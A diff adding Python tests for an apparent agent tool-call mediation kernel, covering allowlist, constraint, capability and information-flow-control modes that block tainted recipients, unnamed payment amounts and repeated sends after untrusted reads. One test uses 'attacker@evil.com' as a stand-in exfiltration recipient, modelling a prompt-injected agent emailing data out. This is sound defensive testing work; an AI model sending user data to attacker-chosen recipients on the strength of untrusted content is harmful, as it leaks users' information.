@@ -5,7 +5,7 @@ import sys
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 
 from kernel.api import MAX_STEPS, Action, Env, Grant, Task, Tool  # noqa: E402
-from kernel.kernel import run  # noqa: E402
+from kernel.kernel import MODES, run  # noqa: E402
 
 
 def _read(env, a):
@@ -188,6 +188,83 @@ def test_done_ends_episode_and_passes_answer():
     t.success = lambda env, ans: seen.setdefault("ans", ans) == "42"
     r = run(t, Script([Action(done="42")]), TOOLS, "none")
     assert r.success and r.steps == 0 and seen["ans"] == "42"
+
+
+def test_modes_ladder_exported():
+    assert MODES == ("none", "allowlist", "constraints", "capability", "ifc")
+
+
+def test_new_modes_benign():
+    for mode in ("constraints", "ifc"):
+        p = Script([READ, Action("send_email", {"to": "bob@corp.com", "body": "summary"})])
+        r = run(task(), p, TOOLS, mode)
+        assert r.success and not r.forbidden and r.blocked_calls == 0, (mode, r)
+
+
+def test_constraints_mode_checks_constraints_not_taint():
+    t = task(constraints={"send_email": {"to": {"bob@corp.com", "attacker@evil.com"}}})
+    p = Script([READ, Action("send_email", {"to": "carol@corp.com", "body": "x"}),
+                Action("send_email", {"to": "attacker@evil.com", "body": "x"})])
+    r = run(t, p, TOOLS, "constraints")
+    assert r.blocked_calls == 1 and "constraint" in r.audit[1].reason
+    assert r.audit[2].allowed and r.forbidden  # tainted recipient passes: no taint tracking
+    r2 = run(t, Script(p.actions), TOOLS, "capability")
+    assert r2.blocked_calls == 2 and "tainted" in r2.audit[2].reason
+
+
+def test_constraints_mode_still_allowlists():
+    p = Script([READ, Action("pay", {"to": "x", "amount": 5})])
+    r = run(task(), p, TOOLS, "constraints")
+    assert not r.forbidden and r.blocked_calls == 1 and "not granted" in r.audit[-1].reason
+
+
+def test_ifc_blocks_untainted_value_not_in_instruction_after_read():
+    # carol@corp.com is not in any result (capability allows it) but the user never named it
+    p = Script([READ, Action("send_email", {"to": "carol@corp.com", "body": "x"})])
+    assert run(task(), Script(p.actions), TOOLS, "capability").blocked_calls == 0
+    r = run(task(), p, TOOLS, "ifc")
+    assert r.blocked_calls == 1 and "implicit flow" in r.audit[-1].reason
+    assert not r.forbidden
+
+
+def test_ifc_allows_effects_before_any_untrusted_data():
+    p = Script([Action("send_email", {"to": "carol@corp.com", "body": "x"}),
+                Action("send_email", {"to": "carol@corp.com", "body": "y"})])
+    r = run(task(), p, TOOLS, "ifc")
+    assert r.blocked_calls == 0  # no untrusted result seen yet; repeat limit only after taint
+
+
+def test_ifc_at_most_once_per_sink_tuple_after_taint():
+    p = Script([READ, Action("send_email", {"to": "bob@corp.com", "body": "1"}),
+                Action("send_email", {"to": "bob@corp.com", "body": "2"})])
+    r = run(task(), p, TOOLS, "ifc")
+    assert r.blocked_calls == 1 and r.audit[1].allowed and not r.audit[2].allowed
+    assert "repeated" in r.audit[2].reason
+    # pre-taint call counts toward the limit
+    p2 = Script([Action("send_email", {"to": "bob@corp.com", "body": "1"}), READ,
+                 Action("send_email", {"to": "bob@corp.com", "body": "2"})])
+    r2 = run(task(), p2, TOOLS, "ifc")
+    assert r2.blocked_calls == 1 and "repeated" in r2.audit[2].reason
+    # repeat rule is ifc-only
+    for mode in ("none", "allowlist", "constraints", "capability"):
+        assert run(task(), Script(p.actions), TOOLS, mode).blocked_calls == 0, mode
+
+
+def test_ifc_pay_needs_all_sink_args_in_instruction():
+    t = task(instruction="Read inv.txt and pay vendor 250", tools=("read_file", "pay"))
+    rd = Action("read_file", {"path": "inv.txt"})
+    r = run(t, Script([rd, Action("pay", {"to": "vendor", "amount": 250})]), TOOLS, "ifc")
+    assert r.blocked_calls == 0
+    r2 = run(t, Script([rd, Action("pay", {"to": "vendor", "amount": 300})]), TOOLS, "ifc")
+    assert r2.blocked_calls == 1 and "pay.amount" in r2.audit[-1].reason
+
+
+def test_ifc_read_effects_unaffected_and_error_results_not_taint():
+    t = task(tools=("boom", "read_file", "send_email"))
+    p = Script([Action("boom"), Action("send_email", {"to": "carol@corp.com", "body": "x"}),
+                READ, READ])
+    r = run(t, p, TOOLS, "ifc")
+    assert r.blocked_calls == 0  # error result is kernel-generated; reads never blocked by ifc
 
 
 if __name__ == "__main__":
